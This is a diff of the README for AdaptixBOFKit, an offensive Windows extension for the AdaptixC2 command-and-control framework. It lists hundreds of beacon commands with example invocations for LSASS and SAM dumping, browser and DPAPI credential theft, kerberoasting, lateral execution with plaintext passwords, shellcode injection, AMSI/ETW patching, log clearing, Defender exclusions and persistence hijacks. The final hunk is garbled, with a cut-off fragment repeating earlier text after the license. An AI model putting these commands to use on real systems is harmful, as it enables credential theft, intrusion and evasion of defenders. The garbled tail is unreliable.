@@ -1,8 +1,8 @@
 # AdaptixBOFKit
 
 A self-contained [AdaptixC2](https://github.com/Adaptix-Framework/AdaptixC2) extension
-that implements **296 Windows x64 BOFs** (**329 registered commands**, including
-aliases) across the kill chain: situational awareness, network/AD enumeration,
+that implements **296 Windows x64 BOFs** (**303 registered commands**) across
+the kill chain: situational awareness, network/AD enumeration,
 credential access, Kerberos key derivation and roasting, token manipulation,
 lateral movement, process injection, privilege escalation, defense evasion,
 persistence and post-exploitation.
@@ -87,14 +87,14 @@ The extension registers command groups:
 
 | Group | Commands |
 |---|---|
-| `AdaptixBOFKit-Recon` (106) | `bof-whoami`, `bof-env`, `bof-ipconfig`, `bof-arp`, `bof-netstat`, `bof-routeprint`, `bof-uptime`, `bof-listpipes`, `bof-drives`, `bof-locale`, `bof-resources`, `bof-windowlist`, `bof-listmods`, `bof-sessions`, `bof-dir`, `bof-proclist`, `bof-services`, `bof-drivers`, `bof-useridletime`, `bof-sessioninfo`, `bof-regqueryrec`, `bof-auditpol`, `bof-findmodule`, `bof-filterdrivers`, `bof-scenum`, `bof-regsession`, `bof-edrrecon`, `bof-enumsysmon`, `bof-whereami`, `bof-enumrwx`, `bof-vulndrivers`, `bof-enumdotnet`, `bof-safeharbor`, `bof-enumdrives`, `bof-enumlib`, `bof-cacls`, `bof-geolocation`, `bof-evtxsearch`, `bof-finduserhooks`, `bof-enumhandles`, `bof-EnumHandles`, `bof-processhandles`, `bof-ProcessListHandles`, `bof-killprocess`, `bof-vssenum`, `bof-wfpenum`, `bof-tasklist`, `bof-netconn`, `bof-driversigs`, `bof-wmi_query`, `bof-msi-search`, `bof-screenspy`, `bof-keylogger`, `bof-browserhist`, `bof-findcreds`, `bof-installedpatches`, `bof-namedpipeserver`, `bof-envvarhunt`, `bof-tokenlist`, `bof-heapwalk`, `bof-heapsniff`, `bof-threadlist`, `bof-vamap`, `bof-stacktrace`, `bof-pebdump`, `bof-lsaplugins`, `bof-secpackages`, `bof-cbtables`, `bof-sysinfodump`, `bof-objectdir`, `bof-kernelobjects`, `bof-minifilterenum`, `bof-callbackenum`, `bof-etwenum`, `bof-wdstatus`, `bof-amsilist`, `bof-ppllist`, `bof-shimdb`, `bof-bamdump`, `bof-amcachehunt`, `bof-prefetchlist`, `bof-syscachehive`, `bof-detecthooks`, `bof-findobjects`, `bof-consolehist`, `bof-installedapps`, `bof-shadowstack-check`, `bof-sccm-enum`, `bof-wsus-check`, `bof-netscaler-check`, `bof-mdicheck`, `bof-aadj-info`, `bof-azuread-enum`, `bof-mitm6-check`, `bof-printercap`, `bof-bitlocker-status`, `bof-drivermap`, `bof-cfi-check`, `bof-rop-gadget-scan`, `bof-ai-surface`, `bof-asr-status`, `bof-wevt-logon-enum`, `bof-session-view`, `bof-com-probe`, `bof-window-handles-enum`, `bof-wallpaper-enum` |
-| `AdaptixBOFKit-Network` (31) | `bof-portscan`, `bof-nslookup`, `bof-netshares`, `bof-netview`, `bof-netuse`, `bof-netuse-list`, `bof-nettime`, `bof-netloggedon`, `bof-netsession`, `bof-listdns`, `bof-probe`, `bof-smbinfo`, `bof-enumwebclient`, `bof-portscanbof`, `bof-netsession2`, `bof-netuse_add`, `bof-nbtscan`, `bof-icmpscan`, `bof-rpcmap`, `bof-dfscoerce`, `bof-porthunt`, `bof-wpadcheck`, `bof-dnscache`, `bof-iptables`, `bof-wifiprofiles`, `bof-arpspoofcheck`, `bof-smbrelay-check`, `bof-petitpotam`, `bof-printerbug`, `bof-shadowcoerce`, `bof-webdav-trigger` |
-| `AdaptixBOFKit-Lateral` (11) | `bof-smbexec`, `bof-wmiexec`, `bof-dcomexec`, `bof-scshell`, `bof-winrm-exec`, `bof-smbexecas`, `bof-wmiexecas`, `bof-dcomexecas`, `bof-scshellas`, `bof-rdphijack`, `bof-winrm-execas` |
-| `AdaptixBOFKit-AD` (49) | `bof-netuser`, `bof-netlocalgroups`, `bof-netlocalgroupmembers`, `bof-domaingroups`, `bof-netgroupmembers`, `bof-passwordpolicy`, `bof-domaininfo`, `bof-ldapsearch`, `bof-addmachineaccount`, `bof-lapsdump`, `bof-netgrouplist`, `bof-netgrouplistmembers`, `bof-netgrouplistmembers2`, `bof-netlocalgrouplist`, `bof-netlocalgrouplistmembers`, `bof-get_password_policy`, `bof-adcs_enum`, `bof-adcs_enum_com`, `bof-adcs_enum_com2`, `bof-ldapsecuritycheck`, `bof-kerberoast`, `bof-spnroast`, `bof-asreproast`, `bof-gpocheck`, `bof-trustdump`, `bof-dacledit`, `bof-shadowcred`, `bof-rbcd`, `bof-dnsdump`, `bof-groupmanagedpw`, `bof-dclist`, `bof-oumap`, `bof-aclsweep`, `bof-msadmcs`, `bof-serviceprincipalmap`, `bof-domainpolicycheck`, `bof-sidhist`, `bof-adminsdcheck`, `bof-delegationcheck`, `bof-exchangeversion`, `bof-exchangeprivesc`, `bof-spraycheck`, `bof-foreignmembers`, `bof-sidfiltercheck`, `bof-laps2dump`, `bof-gpolinkcheck`, `bof-gpoforcepush`, `bof-gpoedit`, `bof-ldapsearch-bofhound` |
-| `AdaptixBOFKit-Creds` (31) | `bof-credman`, `bof-wifi`, `bof-autologon`, `bof-procdump`, `bof-regsave`, `bof-dpapissystem`, `bof-certdump`, `bof-clipboard`, `bof-notethief`, `bof-klist`, `bof-kerbhash`, `bof-dumpwifi`, `bof-wifipasswords`, `bof-vaultdump`, `bof-dpapiblobdec`, `bof-chromecreds`, `bof-recentfiles`, `bof-sshagentkeys`, `bof-lsasecrets`, `bof-dpapimasterkey`, `bof-vaultdump-full`, `bof-chromecreds-abe`, `bof-tgtdeleg`, `bof-ptt`, `bof-dpapi-chrome-v20`, `bof-credphish`, `bof-clipboard-monitor`, `bof-sam-ntload`, `bof-tokenvault`, `bof-wam-accounts`, `bof-certstore-loot` |
-| `AdaptixBOFKit-Privesc-Evasion` (54) | `bof-tokenpriv`, `bof-uacstatus`, `bof-unhook`, `bof-etwpatch`, `bof-amsipatch`, `bof-hidefile`, `bof-cleareventlog`, `bof-add-exclusion`, `bof-enableefs`, `bof-blindeventlog`, `bof-enumexclusions`, `bof-delexclusion`, `bof-get_priv`, `bof-startwebclient`, `bof-dllhijack`, `bof-maketoken`, `bof-stealtoken`, `bof-reverttoken`, `bof-listimpersonation`, `bof-getsystem-svc`, `bof-injectapc`, `bof-injectthread`, `bof-earlybird`, `bof-ghostwrite`, `bof-ppidspoof`, `bof-blockdlls`, `bof-acldeny`, `bof-timestomp`, `bof-schtaskshide`, `bof-threadhide`, `bof-uacbypass`, `bof-printspoofer`, `bof-patchwow64`, `bof-handlestrip`, `bof-aclprotect`, `bof-serviceperms`, `bof-unquotedpaths`, `bof-tokenimpersonate`, `bof-namedpipeimpersonate`, `bof-pplkill`, `bof-patchntdll`, `bof-evtxpatch`, `bof-privkit`, `bof-elevate-trusted`, `bof-stomp-pe`, `bof-parentless`, `bof-wdtoggle`, `bof-mplog-wipe`, `bof-usnjrnl-stomp`, `bof-ads-write`, `bof-ads-exec`, `bof-fiber-exec`, `bof-module-stomping`, `bof-heap-encrypt` |
-| `AdaptixBOFKit-Persistence` (29) | `bof-regquery`, `bof-regset`, `bof-regdelete`, `bof-runkey`, `bof-svc-create`, `bof-svc-delete`, `bof-sc-config`, `bof-sc-start`, `bof-sc-stop`, `bof-schtasksenum`, `bof-schtasksquery`, `bof-schtaskscreate`, `bof-schtasksdelete`, `bof-schtasksrun`, `bof-AddTaskScheduler`, `bof-DelTaskScheduler`, `bof-comhunter`, `bof-trustme`, `bof-addlocalcert`, `bof-addfirewallrule`, `bof-lnkgenerator`, `bof-wmisubscription`, `bof-ifeo`, `bof-ghost-task`, `bof-printmonitor`, `bof-bitsjob`, `bof-netshpersistence`, `bof-appinit`, `bof-startup-lnk` |
-| `AdaptixBOFKit-Post` (18) | `bof-inject`, `bof-hashfile`, `bof-download`, `bof-screenshot`, `bof-enumfiles`, `bof-md5`, `bof-sha1`, `bof-sha256`, `bof-executesession`, `bof-selfdelete`, `bof-prefetchdel`, `bof-clearmplog`, `bof-pebwalk`, `bof-pipeexec`, `bof-syscallstub`, `bof-filedel-secure`, `bof-certstore-drop`, `bof-rpcss-token` |
+| `AdaptixBOFKit-Recon` (101) | `bof-whoami`, `bof-env`, `bof-ipconfig`, `bof-arp`, `bof-netstat`, `bof-routeprint`, `bof-uptime`, `bof-listpipes`, `bof-drives`, `bof-locale`, `bof-resources`, `bof-windowlist`, `bof-listmods`, `bof-sessions`, `bof-dir`, `bof-proclist`, `bof-services`, `bof-drivers`, `bof-useridletime`, `bof-sessioninfo`, `bof-regqueryrec`, `bof-auditpol`, `bof-findmodule`, `bof-filterdrivers`, `bof-scenum`, `bof-regsession`, `bof-edrrecon`, `bof-enumsysmon`, `bof-whereami`, `bof-enumrwx`, `bof-vulndrivers`, `bof-enumdotnet`, `bof-safeharbor`, `bof-cacls`, `bof-geolocation`, `bof-evtxsearch`, `bof-finduserhooks`, `bof-enumhandles`, `bof-processhandles`, `bof-killprocess`, `bof-vssenum`, `bof-wfpenum`, `bof-tasklist`, `bof-netconn`, `bof-driversigs`, `bof-wmi_query`, `bof-msi-search`, `bof-screenspy`, `bof-keylogger`, `bof-browserhist`, `bof-findcreds`, `bof-installedpatches`, `bof-namedpipeserver`, `bof-envvarhunt`, `bof-tokenlist`, `bof-heapwalk`, `bof-heapsniff`, `bof-threadlist`, `bof-vamap`, `bof-stacktrace`, `bof-lsaplugins`, `bof-secpackages`, `bof-cbtables`, `bof-sysinfodump`, `bof-objectdir`, `bof-kernelobjects`, `bof-minifilterenum`, `bof-callbackenum`, `bof-etwenum`, `bof-wdstatus`, `bof-amsilist`, `bof-ppllist`, `bof-shimdb`, `bof-bamdump`, `bof-amcachehunt`, `bof-prefetchlist`, `bof-syscachehive`, `bof-detecthooks`, `bof-findobjects`, `bof-consolehist`, `bof-installedapps`, `bof-shadowstack-check`, `bof-sccm-enum`, `bof-wsus-check`, `bof-netscaler-check`, `bof-mdicheck`, `bof-aadj-info`, `bof-azuread-enum`, `bof-mitm6-check`, `bof-printercap`, `bof-bitlocker-status`, `bof-drivermap`, `bof-cfi-check`, `bof-rop-gadget-scan`, `bof-ai-surface`, `bof-asr-status`, `bof-wevt-logon-enum`, `bof-session-view`, `bof-com-probe`, `bof-window-handles-enum`, `bof-wallpaper-enum` |
+| `AdaptixBOFKit-Network` (28) | `bof-portscan`, `bof-nslookup`, `bof-netshares`, `bof-netview`, `bof-netuse`, `bof-netuse-list`, `bof-nettime`, `bof-netloggedon`, `bof-netsession`, `bof-listdns`, `bof-probe`, `bof-smbinfo`, `bof-enumwebclient`, `bof-nbtscan`, `bof-icmpscan`, `bof-rpcmap`, `bof-dfscoerce`, `bof-porthunt`, `bof-wpadcheck`, `bof-dnscache`, `bof-iptables`, `bof-wifiprofiles`, `bof-arpspoofcheck`, `bof-smbrelay-check`, `bof-petitpotam`, `bof-printerbug`, `bof-shadowcoerce`, `bof-webdav-trigger` |
+| `AdaptixBOFKit-Lateral` (10) | `bof-smbexec`, `bof-wmiexec`, `bof-dcomexec`, `bof-scshell`, `bof-winrm-exec`, `bof-smbexecas`, `bof-wmiexecas`, `bof-dcomexecas`, `bof-scshellas`, `bof-rdphijack` |
+| `AdaptixBOFKit-AD` (41) | `bof-netuser`, `bof-netlocalgroups`, `bof-netlocalgroupmembers`, `bof-domaingroups`, `bof-netgroupmembers`, `bof-passwordpolicy`, `bof-domaininfo`, `bof-ldapsearch`, `bof-addmachineaccount`, `bof-lapsdump`, `bof-adcs_enum`, `bof-ldapsecuritycheck`, `bof-kerberoast`, `bof-spnroast`, `bof-asreproast`, `bof-gpocheck`, `bof-trustdump`, `bof-dacledit`, `bof-shadowcred`, `bof-rbcd`, `bof-dnsdump`, `bof-groupmanagedpw`, `bof-dclist`, `bof-oumap`, `bof-aclsweep`, `bof-msadmcs`, `bof-serviceprincipalmap`, `bof-domainpolicycheck`, `bof-sidhist`, `bof-adminsdcheck`, `bof-delegationcheck`, `bof-exchangeversion`, `bof-exchangeprivesc`, `bof-spraycheck`, `bof-foreignmembers`, `bof-sidfiltercheck`, `bof-laps2dump`, `bof-gpolinkcheck`, `bof-gpoforcepush`, `bof-gpoedit`, `bof-ldapsearch-bofhound` |
+| `AdaptixBOFKit-Creds` (29) | `bof-credman`, `bof-wifi`, `bof-autologon`, `bof-procdump`, `bof-regsave`, `bof-dpapissystem`, `bof-certdump`, `bof-clipboard`, `bof-notethief`, `bof-klist`, `bof-kerbhash`, `bof-vaultdump`, `bof-dpapiblobdec`, `bof-chromecreds`, `bof-recentfiles`, `bof-sshagentkeys`, `bof-lsasecrets`, `bof-dpapimasterkey`, `bof-vaultdump-full`, `bof-chromecreds-abe`, `bof-tgtdeleg`, `bof-ptt`, `bof-dpapi-chrome-v20`, `bof-credphish`, `bof-clipboard-monitor`, `bof-sam-ntload`, `bof-tokenvault`, `bof-wam-accounts`, `bof-certstore-loot` |
+| `AdaptixBOFKit-Privesc-Evasion` (52) | `bof-tokenpriv`, `bof-uacstatus`, `bof-unhook`, `bof-etwpatch`, `bof-amsipatch`, `bof-hidefile`, `bof-cleareventlog`, `bof-add-exclusion`, `bof-enableefs`, `bof-blindeventlog`, `bof-enumexclusions`, `bof-delexclusion`, `bof-dllhijack`, `bof-maketoken`, `bof-stealtoken`, `bof-reverttoken`, `bof-listimpersonation`, `bof-getsystem-svc`, `bof-injectapc`, `bof-injectthread`, `bof-earlybird`, `bof-ghostwrite`, `bof-ppidspoof`, `bof-blockdlls`, `bof-acldeny`, `bof-timestomp`, `bof-schtaskshide`, `bof-threadhide`, `bof-uacbypass`, `bof-printspoofer`, `bof-patchwow64`, `bof-handlestrip`, `bof-aclprotect`, `bof-serviceperms`, `bof-unquotedpaths`, `bof-tokenimpersonate`, `bof-namedpipeimpersonate`, `bof-pplkill`, `bof-patchntdll`, `bof-evtxpatch`, `bof-privkit`, `bof-elevate-trusted`, `bof-stomp-pe`, `bof-parentless`, `bof-wdtoggle`, `bof-mplog-wipe`, `bof-usnjrnl-stomp`, `bof-ads-write`, `bof-ads-exec`, `bof-fiber-exec`, `bof-module-stomping`, `bof-heap-encrypt` |
+| `AdaptixBOFKit-Persistence` (27) | `bof-regquery`, `bof-regset`, `bof-regdelete`, `bof-runkey`, `bof-svc-create`, `bof-svc-delete`, `bof-sc-config`, `bof-sc-start`, `bof-sc-stop`, `bof-schtasksenum`, `bof-schtasksquery`, `bof-schtaskscreate`, `bof-schtasksdelete`, `bof-schtasksrun`, `bof-comhunter`, `bof-trustme`, `bof-addlocalcert`, `bof-addfirewallrule`, `bof-lnkgenerator`, `bof-wmisubscription`, `bof-ifeo`, `bof-ghost-task`, `bof-printmonitor`, `bof-bitsjob`, `bof-netshpersistence`, `bof-appinit`, `bof-startup-lnk` |
+| `AdaptixBOFKit-Post` (15) | `bof-inject`, `bof-hashfile`, `bof-download`, `bof-screenshot`, `bof-enumfiles`, `bof-executesession`, `bof-selfdelete`, `bof-prefetchdel`, `bof-clearmplog`, `bof-pebwalk`, `bof-pipeexec`, `bof-syscallstub`, `bof-filedel-secure`, `bof-certstore-drop`, `bof-rpcss-token` |
 
 All commands are registered for the `beacon` agent on Windows, all listeners.
 
@@ -154,11 +154,11 @@ Extension-Kit.
 | `bof-routeprint` | `bof-routeprint` | IPv4 routing table |
 | `bof-uptime` | `bof-uptime` | Current/boot UTC time and uptime |
 | `bof-listpipes` | `bof-listpipes` | Named pipes |
-| `bof-drives` / `bof-enumdrives` | `bof-drives` | Drive letters, types, total/free MB |
+| `bof-drives` | `bof-drives` | Drive letters, types, total/free MB |
 | `bof-locale` | `bof-locale` | System/user locale and codepages |
 | `bof-resources` | `bof-resources` | Memory, CPU, disk C: |
 | `bof-windowlist` | `bof-windowlist` | Visible top-level windows + PID |
-| `bof-listmods` / `bof-enumlib` | `bof-listmods 1234` | Modules in a process (`0` = current) |
+| `bof-listmods` | `bof-listmods 1234` | Modules in a process (`0` = current) |
 | `bof-sessions` | `bof-sessions` | WTS/RDP sessions, users and clients |
 | `bof-dir` | `bof-dir C:\Windows /s` | Directory listing, optional recursive |
 | `bof-proclist` | `bof-proclist` | PID, PPID, threads, full image path |
@@ -191,8 +191,8 @@ Extension-Kit.
 | `bof-evtxsearch` | `bof-evtxsearch Security "*[System[(EventID=4624)]]" 5 0` | XPath event log query, renders XML; last argument skips newest matches for paging |
 | `bof-finduserhooks` | `bof-finduserhooks ntdll.dll` | Hook heuristics on export prologues |
 | `bof-detecthooks` | `bof-detecthooks ntdll.dll` | Compare live exports with the on-disk image; resolve branch targets outside the module |
-| `bof-enumhandles` / `bof-EnumHandles` | `bof-enumhandles` | Handle count per process |
-| `bof-processhandles` / `bof-ProcessListHandles` | `bof-processhandles 1234` | Handle value, type index and access |
+| `bof-enumhandles` | `bof-enumhandles` | Handle count per process |
+| `bof-processhandles` | `bof-processhandles 1234` | Handle value, type index and access |
 | `bof-killprocess` | `bof-killprocess 1234` | Terminate a process |
 | `bof-vssenum` | `bof-vssenum list` | Shadow copies (`providers` for providers) |
 | `bof-wfpenum` | `bof-wfpenum all 0 100` | WFP filters and sublayers; last two arguments page the listing |
@@ -209,7 +209,7 @@ Extension-Kit.
 | `bof-threadlist` | `bof-threadlist 1234` | Threads with start address, state, TEB and owning module (`0` = current) |
 | `bof-vamap` | `bof-vamap 1234 all 500` | Virtual-address map; filter `all`, `rwx`, `image`, `mapped` or `private` |
 | `bof-stacktrace` | `bof-stacktrace 1234 5678 32` | dbghelp stack walk for a remote thread |
-| `bof-pebdump` / `bof-pebwalk` | `bof-pebdump 0 all` | Alias of `bof-pebwalk`; image/cmdline/env/modules/`flags` |
+| `bof-pebwalk` | `bof-pebwalk 1234 all` | PEB image, command line, environment, modules and `flags` |
 | `bof-lsaplugins` | `bof-lsaplugins` | LSA authentication and notification packages plus lsass modules |
 | `bof-secpackages` | `bof-secpackages` | SSPI security packages and capability flags |
 | `bof-cbtables` | `bof-cbtables` | User-mode hook surface: WNDPROC owner modules, `AppInit_DLLs`, hook-like modules |
@@ -240,15 +240,15 @@ Extension-Kit.
 
 | Command | Example | Notes |
 |---|---|---|
-| `bof-portscan` / `bof-portscanbof` | `bof-portscan 10.0.0.5 22,80,443,8000-8100` | Non-blocking TCP connect scan (500 ms) |
+| `bof-portscan` | `bof-portscan 10.0.0.5 22,80,443,8000-8100` | Non-blocking TCP connect scan (500 ms) |
 | `bof-nslookup` | `bof-nslookup corp.local -t A -s 10.0.0.10` | A/AAAA/CNAME/MX/NS/PTR/TXT/SRV/SOA/ANY |
 | `bof-netshares` | `bof-netshares 10.0.0.5` | SMB shares via `NetShareEnum` |
 | `bof-netview` | `bof-netview CORP` | Domain computer list; LDAP fallback when the Browser service is absent |
-| `bof-netuse` / `bof-netuse_add` | `bof-netuse \\10.0.0.5\C$ CORP\user pass` | Map a remote share |
+| `bof-netuse` | `bof-netuse \\10.0.0.5\C$ CORP\user pass` | Map a remote share |
 | `bof-netuse-list` | `bof-netuse-list` | List mapped network resources |
 | `bof-nettime` | `bof-nettime 10.0.0.5` | Remote clock, timezone and uptime |
 | `bof-netloggedon` | `bof-netloggedon 10.0.0.5` | Users logged on locally/remotely |
-| `bof-netsession` / `bof-netsession2` | `bof-netsession 10.0.0.5` | SMB sessions on a machine |
+| `bof-netsession` | `bof-netsession 10.0.0.5` | SMB sessions on a machine |
 | `bof-listdns` | `bof-listdns` | DNS client resolver cache |
 | `bof-probe` | `bof-probe 10.0.0.5 445` | Single TCP port check |
 | `bof-smbinfo` | `bof-smbinfo 10.0.0.5` | Workstation/domain/OS info |
@@ -272,12 +272,11 @@ Extension-Kit.
 | `bof-wmiexec` | `bof-wmiexec DC01 "cmd.exe /c whoami"` | `Win32_Process::Create` over DCOM/WMI |
 | `bof-dcomexec` | `bof-dcomexec DC01 cmd.exe "/c whoami"` | `Shell.Application` DCOM execution |
 | `bof-scshell` | `bof-scshell DC01 Browser "cmd.exe /c whoami"` | Reconfigure an existing service, then restore it |
-| `bof-winrm-exec` | `bof-winrm-exec DC01 "whoami"` | Native WS-Man over WinHTTP (Create/Command/Receive/Delete) |
+| `bof-winrm-exec` | `bof-winrm-exec DC01 "whoami"` | Native WS-Man over WinHTTP (Create/Command/Receive/Delete); optional `user` and `password` arguments |
 | `bof-smbexecas` | `bof-smbexecas bob pass123 C:\Windows\Temp\beacon.exe` | Run locally as the supplied user, or authenticate to a remote SCM with those creds |
 | `bof-wmiexecas` | `bof-wmiexecas bob pass123 "cmd.exe /c whoami" DC01` | Local run-as, or remote WMI execution as the supplied account |
 | `bof-dcomexecas` | `bof-dcomexecas bob pass123 cmd.exe "/c whoami" DC01` | Local run-as, or remote DCOM `ShellExecute` as the supplied account |
 | `bof-scshellas` | `bof-scshellas bob pass123 Browser "cmd.exe /c whoami" DC01` | Reconfigure a remote service as the supplied account |
-| `bof-winrm-execas` | `bof-winrm-execas bob pass123 DC01 "whoami"` | WS-Man execution with explicit credentials |
 | `bof-rdphijack` | `bof-rdphijack 2 1` | List WTS sessions and hijack target session 2 into your session 1 (SYSTEM) |
 
 The `*-as` commands take a username and password from the operator. They never
@@ -291,11 +290,11 @@ with those credentials.
 | Command | Example | Notes |
 |---|---|---|
 | `bof-netuser` | `bof-netuser administrator CORP` | `USER_INFO_3` details |
-| `bof-netlocalgroups` / `bof-netlocalgrouplist` | `bof-netlocalgroups 10.0.0.5` | Local groups |
-| `bof-netlocalgroupmembers` / `bof-netlocalgrouplistmembers` | `bof-netlocalgroupmembers Administrators` | Local group members |
-| `bof-domaingroups` / `bof-netgrouplist` | `bof-domaingroups CORP` | Domain global groups |
-| `bof-netgroupmembers` / `bof-netgrouplistmembers` / `bof-netgrouplistmembers2` | `bof-netgroupmembers "Domain Admins" CORP` | Domain group members |
-| `bof-passwordpolicy` / `bof-get_password_policy` | `bof-passwordpolicy CORP` | Password and lockout policy |
+| `bof-netlocalgroups` | `bof-netlocalgroups 10.0.0.5` | Local groups |
+| `bof-netlocalgroupmembers` | `bof-netlocalgroupmembers Administrators` | Local group members |
+| `bof-domaingroups` | `bof-domaingroups CORP` | Domain global groups |
+| `bof-netgroupmembers` | `bof-netgroupmembers "Domain Admins" CORP` | Domain group members |
+| `bof-passwordpolicy` | `bof-passwordpolicy CORP` | Password and lockout policy |
 | `bof-domaininfo` | `bof-domaininfo` | Join status, FQDN, DC |
 | `bof-ldapsearch` | `bof-ldapsearch (objectClass=user) cn,sAMAccountName` | Generic LDAP search |
 | `bof-kerberoast` | `bof-kerberoast all` | SPN and AS-REP roastable accounts with password age |
@@ -303,7 +302,6 @@ with those credentials.
 | `bof-lapsdump` | `bof-lapsdump` | Read `ms-Mcs-AdmPwd` from AD |
 | `bof-regsession` | `bof-regsession` | Logged-on SIDs (BOFHound input) |
 | `bof-adcs_enum` | `bof-adcs_enum all` | Local CAs, templates, enrollment services, ESC1 hints |
-| `bof-adcs_enum_com` / `bof-adcs_enum_com2` | `bof-adcs_enum_com templates` | Aliases of `bof-adcs_enum` |
 | `bof-ldapsecuritycheck` | `bof-ldapsecuritycheck` | LDAP signing and channel-binding verdict |
 | `bof-spnroast` | `bof-spnroast` | Request service tickets with SSPI and emit hashcat lines |
 | `bof-asreproast` | `bof-asreproast` | Find `DONT_REQ_PREAUTH` accounts over LDAP |
@@ -330,7 +328,7 @@ with those credentials.
 | Command | Example | Notes |
 |---|---|---|
 | `bof-credman` | `bof-credman` | Windows Credential Manager entries |
-| `bof-wifi` / `bof-dumpwifi` / `bof-wifipasswords` | `bof-wifi` | Wireless profiles and plaintext keys |
+| `bof-wifi` | `bof-wifi` | Wireless profiles and plaintext keys |
 | `bof-autologon` | `bof-autologon` | Winlogon `DefaultPassword` etc. |
 | `bof-procdump` | `bof-procdump 644 C:\Temp\lsass.dmp` | `MiniDumpWriteDump` (full memory) |
 | `bof-regsave` | `bof-regsave HKLM SAM C:\Temp\sam.hive` | Save a hive with `SeBackupPrivilege` |
@@ -363,7 +361,7 @@ with those credentials.
 
 | Command | Example | Notes |
 |---|---|---|
-| `bof-tokenpriv` / `bof-get_priv` | `bof-tokenpriv SeDebugPrivilege` | List privileges or enable one |
+| `bof-tokenpriv` | `bof-tokenpriv SeDebugPrivilege` | List privileges or enable one |
 | `bof-uacstatus` | `bof-uacstatus` | UAC registry settings |
 | `bof-privkit` | `bof-privkit` | Token, UAC, autologon and writable unquoted-service-path triage |
 | `bof-unhook` | `bof-unhook` | Restore ntdll executable sections from disk |
@@ -420,8 +418,8 @@ with those credentials.
 | `bof-sc-stop` | `bof-sc-stop Spooler` | Stop a service |
 | `bof-schtasksenum` | `bof-schtasksenum` | Tasks in all folders, hidden included |
 | `bof-schtasksquery` | `bof-schtasksquery \Microsoft\Windows\Defrag\ScheduledDefrag` | Task state and full XML |
-| `bof-schtaskscreate` / `bof-AddTaskScheduler` | `bof-schtaskscreate Updater C:\Windows\System32\cmd.exe /c calc.exe` | Logon-triggered task via XML |
-| `bof-schtasksdelete` / `bof-DelTaskScheduler` | `bof-schtasksdelete Updater` | Delete a task |
+| `bof-schtaskscreate` | `bof-schtaskscreate Updater C:\Windows\System32\cmd.exe /c calc.exe` | Logon-triggered task via XML |
+| `bof-schtasksdelete` | `bof-schtasksdelete Updater` | Delete a task |
 | `bof-schtasksrun` | `bof-schtasksrun Updater` | Start a task on demand |
 | `bof-comhunter` | `bof-comhunter find` | Find hijackable CLSIDs; `add`, `remove`, `treatas` |
 | `bof-trustme` | `bof-trustme list` | Trust-provider register/unregister (admin, noisy) |
@@ -429,7 +427,6 @@ with those credentials.
 | `bof-addfirewallrule` | `bof-addfirewallrule add AdaptixC2 443 tcp allow` | Add/remove/list firewall rules |
 | `bof-lnkgenerator` | `bof-lnkgenerator C:\Users\Public\Update.lnk C:\Windows\System32\cmd.exe /c calc.exe` | Create a `.lnk` shortcut |
 | `bof-startup-lnk` | `bof-startup-lnk C:\Users\Public\p.exe "" Updater.lnk user` | Write a startup-folder shortcut for logon persistence |
-| `bof-startwebclient` | `bof-startwebclient` | Start the WebClient (WebDAV) service |
 | `bof-wmisubscription` | `bof-wmisubscription Updater "cmd.exe /c calc.exe"` | Permanent WMI filter/consumer/binding (remove supported) |
 | `bof-ifeo` | `bof-ifeo sethc.exe "C:\Windows\System32\cmd.exe"` | Image File Execution Options debugger hijack (`remove`) |
 | `bof-ghost-task` | `bof-ghost-task Updater C:\Windows\System32\cmd.exe /c calc.exe` | Register a task, then deny Users read/execute |
@@ -443,7 +440,7 @@ with those credentials.
 | Command | Example | Notes |
 |---|---|---|
 | `bof-inject` | `bof-inject 1234 C:\Temp\payload.bin` | Read raw shellcode and remote-inject |
-| `bof-hashfile` / `bof-md5` / `bof-sha1` / `bof-sha256` | `bof-sha256 C:\Windows\System32\ntdll.dll` | MD5/SHA1/SHA256 via BCrypt |
+| `bof-hashfile` | `bof-hashfile C:\Windows\System32\ntdll.dll -a sha256` | MD5/SHA1/SHA256 via BCrypt |
 | `bof-download` | `bof-download C:\Temp\out.txt` | Queue through Adaptix downloads |
 | `bof-screenshot` | `bof-screenshot C:\Temp\screen.bmp` | Desktop capture to 32-bit BMP |
 | `bof-enumfiles` | `bof-enumfiles C:\Users *.txt password` | Recursive name/content search |
@@ -487,7 +484,7 @@ The kit covers all **285** `bofs.md` catalog rows. The short version:
   families, SQL-BOF, BYOVD, clipboard-history thieves and similar multi-file
   projects.
 
-The 296 objects / 329 commands include 121 additional native BOFs that do not
+The 296 objects / 303 commands include 121 additional native BOFs that do not
 map to a `bofs.md` row (patch inventory, pipe DACLs, environment/token hunting,
 ICMP/RPC/DFS/port sweeps, pass-the-ticket, credential prompts, PPL reporting,
 ntdll patching, named-pipe execution, heap/address-space inspection, kernel and
@@ -600,6 +597,30 @@ cmd_hello.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
   and prefer `bof-aclprotect restore` / explicit clean-up.
 - `bof-vssenum` and `bof-wfpenum` usually need admin; `bof-schtaskscreate`/`delete` need
   write access to the target task folder. `bof-addlocalcert machine` needs admin.
+- `bof-evtxsearch` renders up to 200 events per call; large XPath queries can be
+  slow inside the agent. Pass the trailing `skip` value to page through newer
+  results. `bof-wfpenum` prints 400 filters/sublayers per section by default;
+  its trailing `skip` and `max` arguments page or widen the listing.
+- `bof-procdump` on LSASS needs an elevated/SYSTEM context and produces a large
+  file; `MiniDumpWithFullMemory` is intentionally used.
+- `bof-regsave` and `bof-dpapissystem` require administrator/SYSTEM; failures are
+  reported by NTSTATUS/Win32 code.
+- `bof-ldapsearch`, `bof-addmachineaccount`, `bof-lapsdump`, `bof-klist` and `bof-kerbhash` run
+  with the current token; `bof-kerbhash` prints derived keys, treat output as a
+  secret.
+- `bof-wifi` plaintext key recovery depends on OS version, privileges and the
+  profile's `protected` flag.
+- `bof-download` buffers the whole file in the agent process (max 128 MB).
+- Always build from source and review before running on a target.
+
+---
+
+## License
+
+MIT for the code in this repository. The Adaptix name and BOF API belong to
+the Adaptix Framework project. The optional official Extension-Kit is GPLv3
+and remains under its own license.
+cess to the target task folder. `bof-addlocalcert machine` needs admin.
 - `bof-evtxsearch` renders up to 200 events per call; large XPath queries can be
   slow inside the agent. Pass the trailing `skip` value to page through newer
   results. `bof-wfpenum` prints 400 filters/sublayers per section by default;
